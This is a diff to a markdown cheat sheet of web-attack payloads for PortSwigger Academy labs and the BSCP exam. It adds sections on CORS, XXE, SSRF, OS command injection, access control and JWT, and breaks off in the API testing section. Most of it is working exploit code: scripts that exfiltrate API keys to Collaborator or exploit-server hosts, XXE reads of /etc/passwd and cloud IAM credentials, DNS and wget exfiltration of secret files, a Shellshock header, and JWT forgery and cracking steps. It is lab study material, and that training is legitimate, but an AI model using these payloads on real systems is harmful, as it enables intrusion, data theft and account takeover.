@@ -25,13 +25,13 @@ topics still to be filled in.
 | 3 | [Cross-Site Request Forgery (CSRF)](#cross-site-request-forgery-csrf) | Filled |
 | 4 | [Clickjacking](#clickjacking) | Filled |
 | 5 | [DOM-Based Vulnerabilities](#dom-based-vulnerabilities) | Filled |
-| 6 | [Cross-Origin Resource Sharing (CORS)](#cross-origin-resource-sharing-cors) | TODO |
-| 7 | [XML External Entity (XXE) Injection](#xml-external-entity-xxe-injection) | TODO |
-| 8 | [SSRF](#ssrf) | TODO |
+| 6 | [Cross-Origin Resource Sharing (CORS)](#cross-origin-resource-sharing-cors) | Filled |
+| 7 | [XML External Entity (XXE) Injection](#xml-external-entity-xxe-injection) | Filled |
+| 8 | [SSRF](#ssrf) | Filled |
 | 9 | [HTTP Request Smuggling](#http-request-smuggling) | Filled |
-| 10 | [OS Command Injection](#os-command-injection) | TODO |
+| 10 | [OS Command Injection](#os-command-injection) | Filled |
 | 11 | [Path Traversal](#path-traversal) | TODO |
-| 12 | [Access Control Vulnerabilities](#access-control-vulnerabilities) | TODO |
+| 12 | [Access Control Vulnerabilities](#access-control-vulnerabilities) | Filled |
 | 13 | [Authentication](#authentication) | TODO |
 | 14 | [WebSockets](#websockets) | TODO |
 | 15 | [Web Cache Poisoning](#web-cache-poisoning) | TODO |
@@ -41,14 +41,15 @@ topics still to be filled in.
 | 19 | [HTTP Host Header](#http-host-header) | TODO |
 | 20 | [OAuth](#oauth) | TODO |
 | 21 | [File Upload Vulnerabilities](#file-upload-vulnerabilities) | TODO |
-| 22 | [JWT](#jwt) | TODO |
+| 22 | [JWT](#jwt) | Filled |
 | 23 | [Prototype Pollution](#prototype-pollution) | TODO |
 | 24 | [GraphQL API Vulnerabilities](#graphql-api-vulnerabilities) | TODO |
 | 25 | [Race Conditions](#race-conditions) | TODO |
 | 26 | [NoSQL Injection](#nosql-injection) | TODO |
-| 27 | [API Testing](#api-testing) | TODO |
+| 27 | [API Testing](#api-testing) | Filled |
 | 28 | [Web Cache Deception](#web-cache-deception) | TODO |
 | 29 | [Essential Skills](#essential-skills) | TODO |
+| 30 | [Server-Side Template Injection (SSTI)](#ssti) | Filled |
 
 ---
 
@@ -418,7 +419,7 @@ Oracle  ' || (SELECT dbms_pipe.receive_message('a',10) FROM dual) || '
 
 ```text
 ' || (select case when (username='administrator' and substr(password,1,1)='a') then pg_sleep(5)  else pg_sleep(-1) end from users)-- PostgreSQL
-' AND IF((SELECT SUBSTRING(password,§1§,1) FROM users WHERE username='administrator')='a', SLEEP(10), 0)-- - MySQL
+' AND IF((SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='a', SLEEP(10), 0)-- - MySQL
 '; IF (SELECT SUBSTRING(password,1,1) FROM users WHERE username='administrator')='a' WAITFOR DELAY '0:0:10'-- MSSQL
 ' || (SELECT CASE WHEN (SELECT SUBSTR(password,1,1) FROM users WHERE username='administrator')='a' THEN 'a'||dbms_pipe.receive_message('a',10) ELSE NULL END FROM dual)--
 ```
@@ -1602,15 +1603,428 @@ javascript:document.location='https://YOUR-COLLABORATOR.oastify.com/?c='+documen
 
 ## Cross-Origin Resource Sharing (CORS) {#cross-origin-resource-sharing-cors}
 
-> **TODO** - add Cross-Origin Resource Sharing (CORS) payloads.
+Payloads from the verified write-up ([CORS](/posts/CORS/)) plus the exam-adapted variants from the BSCP study repos. Every lab here is the same shape: a trusted origin + `Access-Control-Allow-Credentials: true` + a credentialed XHR that reads `/accountDetails` and exfiltrates the admin's `apikey`. Quick identification: add `Origin: https://evil.com` to a sensitive request (then `Origin: null`, then the target's `http://` subdomains) and look for the origin reflected back together with `Access-Control-Allow-Credentials: true`.
+
+### Lab: CORS vulnerability with basic origin reflection
+
+**Payloads**
+
+```html
+<script>
+var xhr = new XMLHttpRequest();
+xhr.onreadystatechange = function () {
+  if (xhr.readyState === XMLHttpRequest.DONE && xhr.status === 200) {
+    location = '/log?key=' + encodeURIComponent(xhr.responseText);
+  }
+}
+xhr.open("GET", "https://YOUR-LAB-ID.web-security-academy.net/accountDetails", true);
+xhr.withCredentials = true;
+xhr.send(null);
+</script>
+```
+
+- The server reflects any `Origin` and answers `Access-Control-Allow-Credentials: true`. `xhr.withCredentials = true` is the key line — it makes the browser attach the victim's session cookie. The response leaves via a top-level navigation to `/log` (not blocked by CORS), landing in the exploit-server access log.
+
+**Exam payload (Collaborator exfil):**
+
+```html
+<script>
+var req = new XMLHttpRequest();
+req.onload = function () {
+  location = 'https://YOUR-COLLABORATOR.oastify.com/?api=' + encodeURIComponent(req.responseText);
+};
+req.open('GET', 'https://YOUR-LAB-ID.web-security-academy.net/accountDetails', true);
+req.withCredentials = true;
+req.send();
+</script>
+```
+
+### Lab: CORS vulnerability with trusted null origin
+
+**Payloads**
+
+```html
+<iframe sandbox="allow-scripts allow-top-navigation allow-forms" srcdoc="<script>
+    var req = new XMLHttpRequest();
+    req.onload = reqListener;
+    req.open('get','https://YOUR-LAB-ID.web-security-academy.net/accountDetails',true);
+    req.withCredentials = true;
+    req.send();
+
+    function reqListener() {
+        location='https://exploit-YOUR-ID.exploit-server.net/log?key='+encodeURIComponent(this.responseText);
+    };
+</script>"></iframe>
+```
+
+- A sandboxed iframe without `allow-same-origin` runs with `Origin: null` — the origin the server trusts. `allow-scripts` runs the inline script; `allow-top-navigation` lets the `location=` exfil fire.
+
+**Exam payload (repo variant, base64 the stolen key):**
+
+```html
+<iframe sandbox="allow-scripts" srcdoc="<script>
+var req = new XMLHttpRequest();
+req.onload= sendAPI;
+req.withCredentials = true;
+req.open('GET','https://YOUR-LAB-ID.web-security-academy.net/accountDetails',true);
+req.send();
+function sendAPI() {
+  location='https://YOUR-COLLABORATOR.oastify.com/?api='+btoa(req.responseText);
+};
+</script>"></iframe>
+```
+
+### Lab: CORS vulnerability with trusted insecure protocols
+
+**Payloads**
+
+```html
+<script>
+document.location = "http://stock.YOUR-LAB-ID.web-security-academy.net/?productId=<script>var req=new XMLHttpRequest();req.onload=function(){location='https://exploit-YOUR-ID.exploit-server.net/log?key='%2bencodeURIComponent(this.responseText)};req.open('get','https://YOUR-LAB-ID.web-security-academy.net/accountDetails',true);req.withCredentials=true;req.send();%3c/script>&storeId=1"
+</script>
+```
+
+- The `http://` stock subdomain is trusted for CORS, and its `productId` parameter reflects XSS. XSS on a trusted origin = CORS bypass. `%3c` stops the outer `<script>` from closing early; `%2b` protects the `+` from query-string decoding.
+
+**Exam payload (repo variant):**
+
+```html
+<script>
+  location="http://stock.YOUR-LAB-ID.web-security-academy.net/?productId=%3cscript>var req = new XMLHttpRequest();req.onload=sendAPI;req.withCredentials = true;req.open('GET','https://YOUR-LAB-ID.web-security-academy.net/accountDetails',true);req.send();function sendAPI(){  location='https://YOUR-COLLABORATOR.oastify.com?api='%2Bbtoa(req.responseText);};%3c/script>&storeId=5"
+</script>
+```
+
+- Exam workflow (DingyShark/py-us3r): confirm `Access-Control-Allow-Credentials` on `/accountDetails` → find the trusted `stock.` origin in the ACAO allow-list → prove XSS with `<script>alert(1)</script>` in `productId` → deliver the chain. The admin `apikey` returned by `/accountDetails` is the prize.
 
 ## XML External Entity (XXE) Injection {#xml-external-entity-xxe-injection}
 
-> **TODO** - add XML External Entity (XXE) Injection payloads.
+Payloads from the verified write-up ([XXE/XML](/posts/XML/)) plus the exam-adapted variants from the BSCP study repos. The injection point in the labs is the `checkStock` XML body (`/product/stock`); the exam prize is usually `/home/carlos/secret` via an admin user-import XML form. Repo rule of thumb: scan the **whole** request (not just targeted) — Burp flags XXE in the stock-check body most of the time.
+
+### Lab: Exploiting XXE using external entities to retrieve files
+
+**Payloads**
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE stockCheck [<!ENTITY xxe SYSTEM "file:///etc/passwd">]>
+<stockCheck><productId>
+&xxe;
+</productId><storeId>1</storeId></stockCheck>
+```
+
+- `SYSTEM` marks the entity external — the parser fetches the file and substitutes `&xxe;` into the response. Start with `/etc/passwd` (Linux) or `C:\windows\system32\drivers\etc\hosts` (Windows) to confirm the read works.
+
+**Exam payload (read the secret):**
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE stockCheck [<!ENTITY xxe SYSTEM "file:///home/carlos/secret">]>
+<stockCheck><productId>
+&xxe;
+</productId><storeId>1</storeId></stockCheck>
+```
+
+### Lab: Exploiting XXE to perform SSRF attacks
+
+**Payloads**
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/"> ]>
+<stockCheck><productId>
+&xxe;
+</productId><storeId>1</storeId></stockCheck>
+```
+
+- Error messages (`Invalid product ID: latest`) leak the directory names — walk them one by one to the IAM credential file:
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [<!ENTITY xxe SYSTEM "http://169.254.169.254/latest/meta-data/iam/security-credentials/admin"> ]>
+<stockCheck><productId>
+&xxe;
+</productId><storeId>1</storeId></stockCheck>
+```
+
+### Lab: Blind XXE with out-of-band interaction
+
+**Payloads**
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [ <!ENTITY ext SYSTEM "http://YOUR-COLLABORATOR.oastify.com" > ]>
+<stockCheck>
+  <productId>&ext;</productId>
+  <storeId>1</storeId>
+</stockCheck>
+```
+
+- Poll Burp Collaborator for the DNS/HTTP callback to confirm the parser resolves external entities.
+
+### Lab: Blind XXE with out-of-band interaction via XML parameter entities
+
+**Payloads**
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [ <!ENTITY % ext SYSTEM "http://YOUR-COLLABORATOR.oastify.com"> %ext; ]>
+<stockCheck>
+  <productId>2</productId>
+  <storeId>1</storeId>
+</stockCheck>
+```
+
+- When the app forbids general entities in the document content, use a **parameter** entity (`%`): declared and referenced inside the DTD only, and the reference still triggers the network request.
+
+### Lab: Exploiting blind XXE to exfiltrate data using a malicious external DTD
+
+**Payloads**
+
+Host this DTD on the exploit server (file `/exploit` or `/exploit.dtd`):
+
+```xml
+<!ENTITY % file SYSTEM "file:///etc/hostname">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://YOUR-COLLABORATOR.oastify.com/?X=%file;'>">
+%eval;
+%exfil;
+```
+
+Then point the injection at it:
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE stockCheck [ <!ENTITY % ext SYSTEM "https://exploit-YOUR-ID.exploit-server.net/exploit"> %ext; ]>
+<stockCheck>
+  <productId>2</productId>
+  <storeId>1</storeId>
+</stockCheck>
+```
+
+- `%eval;` re-parses its value as markup, defining `%exfil;` whose URI contains the file contents — the data lands in the Collaborator query string. `&#x25;` is the escaped `%`.
+
+**Exam payload (py-us3r admin user-import variant, reads `/home/carlos/secret`):**
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<!DOCTYPE foo [<!ENTITY %xxe SYSTEM "https://<EXPLOIT-SERVER>/exploit.dtd">%xxe;]>
+  <users>
+    <user>
+      <username>Example1</username>
+      <email>example1@domain.com</email>
+    </user>
+    <user>
+      <username>&xxe;</username>
+      <email>example2@domain.com</email>
+    </user>
+  </users>
+```
+
+With the hosted DTD:
+
+```xml
+<!ENTITY % file SYSTEM "file:///home/carlos/secret">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'http://YOUR-COLLABORATOR.oastify.com/?x=%file;'>">
+%eval;
+%exfil;
+```
+
+### Lab: Exploiting blind XXE to retrieve data via error messages
+
+**Payloads**
+
+External DTD on the exploit server — deliberately nonexistent path so the parser error contains the file:
+
+```xml
+<!ENTITY % file SYSTEM "file:///etc/passwd">
+<!ENTITY % eval "<!ENTITY &#x25; exfil SYSTEM 'file:///invalid/%file;'>">
+%eval;
+%exfil;
+```
+
+Same DOCTYPE delivery as the previous lab. The `FileNotFoundException` message reflects the full path — i.e. the file contents.
+
+### Lab: Exploiting XInclude to retrieve files
+
+**Payloads**
+
+```xml
+<test xmlns:xi="http://www.w3.org/2001/XInclude"><xi:include href="file:///etc/passwd" parse="text" /></test>
+```
+
+- Use when the app blocks `<!ENTITY>` ("Entities are not allowed for security reasons"). Inject it into the parameter value (e.g. `productId=1<test ...>...`). `parse="text"` renders the file as plain text. Same namespace + tag works in the UCSYCTF "Space X" challenge ([write-up](/posts/ucsyctf2026-web/#space-x-100-marks)) with `&#x2e;&#x2e;&#x2f;` traversal for `flag.txt`.
+
+**Repo variant (DingyShark):**
+
+```xml
+<foo xmlns:xi="http://www.w3.org/2001/XInclude">
+<xi:include parse="text" href="file:///etc/passwd"/></foo>
+```
+
+### Lab: Exploiting XXE via image file upload
+
+**Payloads**
+
+```xml
+<?xml version="1.0" standalone="yes"?>
+<!DOCTYPE svg [
+  <!ENTITY xxe SYSTEM "file:///etc/hostname">
+]>
+<svg xmlns="http://www.w3.org/2000/svg"
+     width="300"
+     height="200">
+  <text x="10" y="20" font-size="16">&xxe;</text>
+</svg>
+```
+
+- Apache Batik resolves the entity **before** rendering, so the hostname is baked into the avatar image. A bare `<image xlink:href="file://...">` fails — the entity must be referenced inside a `<text>` element.
+
+### Lab: Exploiting XXE to retrieve data by repurposing a local DTD
+
+**Payloads**
+
+When you cannot host a DTD, hijack one that already exists on the server (find paths with the [dtd-finder](https://github.com/GoSecure/dtd-finder) list in Intruder, **without** URL-encoding):
+
+```xml
+<!DOCTYPE message [
+    <!ENTITY % local_dtd SYSTEM "file:///usr/share/xml/fontconfig/fonts.dtd">
+    <!ENTITY % constant 'aaa)>
+            <!ENTITY &#x25; file SYSTEM "file:///etc/passwd">
+            <!ENTITY &#x25; eval "<!ENTITY &#x26;#x25; error SYSTEM &#x27;file:///patt/&#x25;file;&#x27;>">
+            &#x25;eval;
+            &#x25;error;
+            <!ELEMENT aa (bb'>
+    %local_dtd;
+]>
+<message>Text</message>
+```
+
+- Your `%constant` declaration is parsed **before** `%local_dtd;` resolves, so your value wins; the `aaa)>` closes the original declaration early and your nested entities get parsed. Other known local DTDs: `/usr/share/yelp/dtd/docbookx.dtd` (Linux), `C:\Windows\System32\wbem\xml\cim20.dtd` (Windows).
+
+### Exam variant: admin user import via XML (OS command injection)
+
+**Payloads**
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<users>
+    <user>
+        <username>Example1</username>
+        <email>example1@domain.com&`nslookup -q=cname $(cat /home/carlos/secret).YOUR-COLLABORATOR.oastify.com`</email>
+    </user>
+</users>
+```
+
+- DingyShark/py-us3r stage-3 pattern: the admin panel's XML user import runs the email field through a shell. The `nslookup -q=cname $(cat ...)` form works even with DNS-only callbacks — read the secret out of the subdomain in Collaborator.
 
 ## SSRF {#ssrf}
 
-> **TODO** - add SSRF payloads.
+Payloads from the verified write-up ([SSRF](/posts/ssrf/)) plus the bypass lists from the BSCP study repos. The labs inject through `stockApi` in the check-stock feature; the repos' exam tip is that **SSRF and XXE live in the same `/product/stock` place**, and an SSRF found on the exam can read files via an internal-only service on `localhost:6566`.
+
+### Lab: Basic SSRF against the local server
+
+**Payloads**
+
+```text
+stockApi=http://localhost/admin
+```
+
+- Then chain the delete: `http://localhost/admin/delete?username=carlos`.
+
+### Lab: Basic SSRF against another backend system
+
+**Payloads**
+
+```text
+stockApi=http://192.168.0.X:8080/admin
+```
+
+- Intruder the last octet (1-255) — the live host answers 404 where everything else 500s (repo variant found `.34`), then append `/admin` and `/admin/delete?username=carlos`.
+
+### Lab: Blind SSRF with out-of-band detection
+
+**Payloads**
+
+```http
+Referer: http://YOUR-COLLABORATOR.oastify.com
+```
+
+- The analytics fetcher requests the `Referer` URL when a product page loads. `User-Agent` is often vulnerable too — the Collaborator Everywhere extension auto-injects both.
+
+### Lab: SSRF with blacklist-based input filter
+
+**Payloads**
+
+```text
+stockApi=http://127.1/admin
+```
+
+- `127.1` slips past the `127.0.0.1`/`localhost` blacklist. For the `/admin` path filter, double-encode only the first character: `%25%36%31` decodes once to `a`, so the regex never sees `admin`.
+
+**Repo bypass list (botesjuan/DingyShark):**
+
+```text
+http://2130706433          (decimal)
+http://0x7f.0x0.0x0.0x1    (hex)
+http://0177.0.0.01         (octal)
+http://0177.0.0.0x1        (mixed)
+http://127.127.127.127
+http://[::1]   http://[0000::1]   http://[0:0:0:0:0:ffff:127.0.0.1]
+```
+
+### Lab: SSRF with filter bypass via open redirection vulnerability
+
+**Payloads**
+
+```text
+/product/nextProduct?currentProductId=1&path=http://192.168.0.12:8080/admin/delete?username=carlos
+```
+
+Fully URL-encoded as the `stockApi` value:
+
+```text
+%2f%70%72%6f%64%75%63%74%2f%6e%65%78%74%50%72%6f%64%75%63%74%3f%63%75%72%72%65%6e%74%50%72%6f%64%75%63%74%49%64%3d%31%26%70%61%74%68%3d%68%74%74%70%3a%2f%2f%31%39%32%2e%31%36%38%2e%30%2e%31%32%3a%38%30%38%30%2f%61%64%6d%69%6e%2f%64%65%6c%65%74%65%3f%75%73%65%72%6e%61%6d%65%3d%63%61%72%6c%6f%73
+```
+
+- The server fetches the whitelisted redirector, which forwards to the internal host. Repo short form: `stockApi=/product/nextProduct?currentProductId=2%26path%3dhttp://192.168.0.12:8080/admin`.
+
+### Lab: SSRF with whitelist-based input filter
+
+**Payloads**
+
+```text
+stockApi=http://localhost%2523@stock.weliketoshop.net/admin/delete?username=carlos
+```
+
+- The whitelist only checks the string `stock.weliketoshop.net`. `%2523` double-decodes to `#`, so the whitelist parser sees `localhost` as the host and treats `stock.weliketoshop.net` as a fragment — while the connection still goes to `localhost`.
+
+### Lab: Blind SSRF with Shellshock exploitation
+
+**Payloads**
+
+```http
+User-Agent: () { :; }; /bin/nslookup $(whoami).YOUR-COLLABORATOR.oastify.com
+Referer: http://192.168.0.X:8080
+```
+
+- Intruder the `X` (1-255); the Collaborator poll reveals the internal OS user in the subdomain.
+
+### Exam variants
+
+**File read via internal service on `localhost:6566` (DingyShark):**
+
+```text
+stockApi=http://localhost:6566/home/carlos/secret
+```
+
+**Admin panel "Download report as PDF" SSRF (DingyShark/py-us3r stage 3):**
+
+```html
+<iframe src='http://localhost:6566/secret' height='500' width='500'>
+```
+
+- The PDF renderer (wkhtmltopdf) fetches the iframe server-side; the rendered report contains the secret.
+
+**Gopher (from the write-up):** arbitrary raw bytes to internal TCP services — build the request, URL-encode it once, then encode the whole `gopher://` URL again when it travels inside a POST parameter (`%25` per layer).
 
 ## HTTP Request Smuggling {#http-request-smuggling}
 
@@ -2237,7 +2651,114 @@ If driving Burp through MCP, check the response status line of `send_http1_reque
 
 ## OS Command Injection {#os-command-injection}
 
-> **TODO** - add OS Command Injection payloads.
+Payloads from the verified write-up ([Command Injection](/posts/command_injection/)) plus the exam adaptations from the BSCP study repos. The injection point in the labs is the feedback form (usually the `email` field); the exam prize is `cat /home/carlos/secret` over an OOB channel. **DingyShark warning:** the `curl` backtick payload that works in the labs fails on the exam — standardize on the `nslookup -q=cname $(cat ...)` subdomain-exfil form, which works even with DNS-only callbacks.
+
+### Lab: OS command injection, simple case
+
+**Payloads**
+
+```text
+storeId=2; whoami
+```
+
+- Output is appended to the stock-check response. Separators to try: `;`, `|`, `||`, `&&`, `\n`, `$()`.
+
+### Lab: Blind OS command injection with time delays
+
+**Payloads**
+
+```text
+; sleep 10 #
+||sleep+10||
+```
+
+URL-encode with Ctrl+U in Burp and try each input field. Repo variant:
+
+```text
+email=x||ping+-c+10+127.0.0.1||
+```
+
+### Lab: Blind OS command injection with output redirection
+
+**Payloads**
+
+```text
+%0a whoami > /var/www/images/output.txt #
+```
+
+Then fetch `https://LAB-ID/image?filename=output.txt`. Repo variant:
+
+```text
+email=||whoami>/var/www/images/output.txt||
+```
+
+Common web roots: `/var/www/html/`, `/var/www/`, `/var/www/images/`, `/usr/local/apache2/htdocs/`.
+
+### Lab: Blind OS command injection with out-of-band interaction
+
+**Payloads**
+
+```text
+& nslookup YOUR-COLLABORATOR.oastify.com #
+```
+
+Repo variant:
+
+```text
+email=x||nslookup+x.YOUR-COLLABORATOR.oastify.com||
+```
+
+- Poll Collaborator to identify the vulnerable field. `nslookup`, `dig`, `curl`, `wget` all work.
+
+### Lab: Blind OS command injection with out-of-band data exfiltration
+
+**Payloads**
+
+```text
++%26+nslookup+$(whoami).YOUR-COLLABORATOR.oastify.com+%23
+```
+
+(already URL-encoded; decoded: `& nslookup $(whoami).YOUR-COLLABORATOR.oastify.com #`)
+
+- The command output arrives as a subdomain label in the DNS query. Repo variant: ``email=||nslookup+`whoami`.YOUR-COLLABORATOR.oastify.com||``.
+
+**Exam payload (DingyShark/py-us3r — read the secret, not just whoami):**
+
+```text
+nslookup -q=cname $(cat /home/carlos/secret).YOUR-COLLABORATOR.oastify.com
+```
+
+### Bypass tips (from the write-up)
+
+```text
+%0a       newline — try when other characters are filtered
+${IFS}    space bypass
+%09       tab (URL-encoded)
+```
+
+### Exam variant: admin panel ImgSize command injection (DingyShark)
+
+```text
+/admin-panel/admin_image?image=/blog/posts/50.jpg&ImageSize="200||nslookup+$(cat+/home/carlos/secret).YOUR-COLLABORATOR.oastify.com%26"
+```
+
+or:
+
+```text
+ImgSize="`/usr/bin/wget%20--post-file%20/home/carlos/secret%20https://YOUR-COLLABORATOR.oastify.com/`"
+```
+
+### Exam variant: OS command injection inside XML admin user import
+
+```xml
+<?xml version="1.0" encoding="UTF-8"?>
+<users>
+    <user>
+        <username>Example1</username>
+        <email>example1@domain.com&`nslookup -q=cname $(cat /home/carlos/secret).YOUR-COLLABORATOR.oastify.com`</email>
+    </user>
+</users>
+```
 
 ## Path Traversal {#path-traversal}
 
@@ -2245,7 +2766,159 @@ If driving Burp through MCP, check the response status line of `send_http1_reque
 
 ## Access Control Vulnerabilities {#access-control-vulnerabilities}
 
-> **TODO** - add Access Control Vulnerabilities payloads.
+Techniques from the verified write-up ([Broken Access Control](/posts/access_control/)) plus the exam adaptations from the BSCP study repos. These labs are mostly parameter tampering — the payloads are the values you inject into cookies, JSON bodies, headers, URLs and methods. Stage-2 exam pattern: find `roleid`/`Admin` in a response or cookie and flip it.
+
+### Lab: Unprotected admin functionality
+
+**Payloads**
+
+```text
+GET /administrator-panel HTTP/1.1
+```
+
+- Found via `robots.txt` (`Disallow: /administrator-panel`) or gobuster with SecLists: `gobuster dir -u http://LAB_URL -w /usr/share/wordlists/seclists/Discovery/Web-Content/common.txt`.
+
+### Lab: Unprotected admin functionality with unpredictable URL
+
+**Payloads**
+
+```text
+(view-page-source → JS reveals the admin path)
+```
+
+- Search every loaded script (`Ctrl+U`, DevTools `Ctrl+Shift+F`) for `admin`, `panel`, `dashboard`.
+
+### Lab: User role controlled by request parameter
+
+**Payloads**
+
+```text
+Cookie: session=...; Admin=true
+```
+
+- The login response sets a forgeable `Admin=false` cookie/value — flip it to `true` and `/admin` opens.
+
+### Lab: User role can be modified in user profile
+
+**Payloads**
+
+```json
+{"email": "you@example.com", "roleid": 2}
+```
+
+- The email-change response leaks `roleid` in JSON. Add/modify it to `2` (admin). **DingyShark exam tip:** if `0-10` don't work, Intruder-brute `roleid` from 0 to 100.
+
+**Exam variant (py-us3r stage 2 — roleid smuggled into the update-email request):**
+
+```http
+POST /update-email HTTP/1.1
+...
+
+{
+	"email":"test@test.com",
+	"roleid":$0$
+}
+```
+
+(`$0$` = Intruder numeric payload 0-100.)
+
+### Lab: User ID controlled by request parameter
+
+**Payloads**
+
+```text
+GET /my-account?id=carlos HTTP/1.1
+```
+
+- Classic IDOR: change `?id=wiener` to `?id=carlos` and read the API key.
+
+### Lab: User ID controlled by request parameter with unpredictable user IDs
+
+**Payloads**
+
+```text
+GET /blogs?userId=<CARLOS-GUID> HTTP/1.1
+GET /my-account?id=<CARLOS-GUID> HTTP/1.1
+```
+
+- GUIDs leak from post author links (`/blogs?userId=8a202b10-...`). Grab carlos's GUID from his posts, then swap it into the account page.
+
+### Lab: User ID controlled by request parameter with data leakage in redirect
+
+**Payloads**
+
+```text
+Intercept GET /my-account?id=wiener → change to ?id=carlos → Forward (do not follow the redirect in the browser)
+```
+
+- carlos's API key leaks in the response **body** before the 302 to login. Browser follow hides it; Burp Forward shows it.
+
+### Lab: URL-based access control can be circumvented
+
+**Payloads**
+
+```http
+GET /?username=carlos HTTP/1.1
+X-Original-URL: /admin/delete
+```
+
+- The front-end bans `/admin/*`; the back-end framework honors `X-Original-URL`. Repo short form: `X-Original-Url: /admin`. Try also `X-Rewrite-URL`.
+
+### Lab: User ID controlled by request parameter with password disclosure
+
+**Payloads**
+
+```text
+GET /my-account?id=administrator HTTP/1.1
+```
+
+- The account page renders the real password in the masked input's `value` attribute: `<input type="password" name="password" value="[actual]">`. Log in with it, delete carlos.
+
+### Lab: Insecure direct object references
+
+**Payloads**
+
+```text
+GET /download-transcript/1.txt HTTP/1.1
+```
+
+- Chat transcripts are sequential static files. Your download is `2.txt`; `1.txt` belongs to carlos and contains his plaintext password.
+
+### Lab: Method-based access control can be circumvented
+
+**Payloads**
+
+```http
+GET /admin-roles?username=wiener&action=upgrade HTTP/1.1
+Cookie: session=<WIENER-SESSION>
+```
+
+- Access control is enforced on POST only — resend the same action as GET with your own (low-privileged) session cookie.
+
+### Lab: Multi-step process with no access control on one step
+
+**Payloads**
+
+```http
+POST /admin-roles HTTP/1.1
+Cookie: session=<WIENER-SESSION>
+
+username=wiener&action=upgrade
+```
+
+- Replay only the **final confirmation** request with wiener's cookie — the step never visited has no check.
+
+### Lab: Referer-based access control
+
+**Payloads**
+
+```http
+GET /admin-roles?username=wiener&action=upgrade HTTP/1.1
+Referer: https://LAB-ID.web-security-academy.net/admin
+Cookie: session=<WIENER-SESSION>
+```
+
+- The server authorizes on the `Referer` header alone — keep the admin Referer, swap in wiener's cookie.
 
 ## Authentication {#authentication}
 
@@ -2285,7 +2958,111 @@ If driving Burp through MCP, check the response status line of `send_http1_reque
 
 ## JWT {#jwt}
 
-> **TODO** - add JWT payloads.
+Payloads and workflows from the verified write-up ([JWT](/posts/JWT/)) plus the JWT Editor steps from the BSCP study repos. Use the **JWT Editor** (or JSON Web Tokens) Burp extension. Universal check order: (1) signature verified? (2) `alg: none` accepted? (3) weak symmetric key? (4) `jwk` injection? (5) `jku` injection? (6) `kid` path traversal.
+
+### Lab: JWT authentication bypass via unverified signature
+
+**Payloads**
+
+```text
+# 1. confirm — append junk to the signature, request still accepted:
+<HEADER>.<PAYLOAD>.<SIGNATURE>wwww
+
+# 2. exploit — decode the payload, set sub=administrator, re-encode (signature untouched):
+<HEADER>.eyJpc3MiOiJwb3J0c3dpZ2dlciIsImV4cCI6MTc5MTc5MTgwNSwic3ViIjoiYWRtaW5pc3RyYXRvciJ9.<ORIGINAL-SIGNATURE>
+```
+
+### Lab: JWT authentication bypass via flawed signature verification
+
+**Payloads**
+
+```json
+{
+    "kid": "<KEEP-ORIGINAL-KID>",
+    "alg": "none"
+}
+```
+
+```text
+<NEW-HEADER-BASE64>.<PAYLOAD-BASE64>.
+```
+
+- Always keep the trailing `.` — it represents the now-empty signature. Use when the server rejects garbage-appended signatures but accepts unsigned ones.
+
+### Lab: JWT authentication bypass via weak signing key
+
+**Payloads**
+
+```bash
+hashcat -a 0 -m 16500 <full_jwt_token> <wordlist>
+# wordlists: rockyou.txt (DingyShark) or https://github.com/wallarm/jwt-secrets
+```
+
+- Symmetric (HS256) tokens only. The lab secret was `secret1` — **base64-encode it** before pasting into the JWT Editor symmetric key (`k` field), set `"sub": "administrator"`, sign, send.
+
+### Lab: JWT authentication bypass via jwk header injection
+
+**Payloads**
+
+```text
+JWT Editor → Keys → New RSA Key → Generate
+Repeater → JSON Web Token tab → Attack (bottom) → Embed JWK → select your key → OK
+```
+
+- The server verifies with the public key you embedded in the `jwk` header, so a token signed with your private key validates. Change `"sub": "administrator"` first, then embed.
+
+### Lab: JWT authentication bypass via jku header injection
+
+**Payloads**
+
+Host this JWK Set on the exploit server (the field must be `keys`, plural):
+
+```json
+{
+    "keys": [
+        {
+            "kty": "RSA",
+            "e": "AQAB",
+            "kid": "<YOUR-GENERATED-KEY-KID>",
+            "n": "<YOUR-GENERATED-KEY-MODULUS>"
+        }
+    ]
+}
+```
+
+JWT header:
+
+```json
+{
+    "kid": "<YOUR-GENERATED-KEY-KID>",
+    "jku": "https://exploit-YOUR-ID.exploit-server.net/",
+    "alg": "RS256"
+}
+```
+
+- Set `"sub": "administrator"` in the payload and **sign with your private key**. The server fetches your JWK Set, matches the `kid`, and verifies with your public key.
+
+### Lab: JWT authentication bypass via kid header path traversal
+
+**Payloads**
+
+```text
+kid: ../../../../../../dev/null
+```
+
+JWT Editor → Keys → New Symmetric Key → Generate → set `k` to:
+
+```text
+AA==
+```
+
+- The server loads the key from `/opt/keys/{kid}` → traversal lands on `/dev/null` (empty file). `AA==` is the base64 encoding of an empty key (`echo -n "\0" | base64`). Set `"sub": "administrator"` and sign with that key.
+- Real-world chain: the [Streamcore](/posts/yeswehackstreamcore/) dojo points `kid` at a known-content file (`../README`) to forge an admin token.
+
+### Exam notes (repos)
+
+- DingyShark: weak keys are flagged by Burp's **passive scanner** — don't skip it.
+- All six attacks end the same way: `"sub": "administrator"` → `/admin` → `/admin/delete?username=carlos`.
 
 ## Prototype Pollution {#prototype-pollution}
 
@@ -2305,7 +3082,99 @@ If driving Burp through MCP, check the response status line of `send_http1_reque
 
 ## API Testing {#api-testing}
 
-> **TODO** - add API Testing payloads.
+Payloads and workflows from the verified write-up ([API Testing](/posts/api/)). The labs revolve around the `/api` endpoint family: enumerate with `OPTIONS`, read the API docs page, and abuse JSON bodies. Always inspect JS bundles (`static.js`, `main.*.js`) — they leak routes and parameter names.
+
+### Lab: Exploiting an API endpoint using documentation
+
+**Payloads**
+
+```http
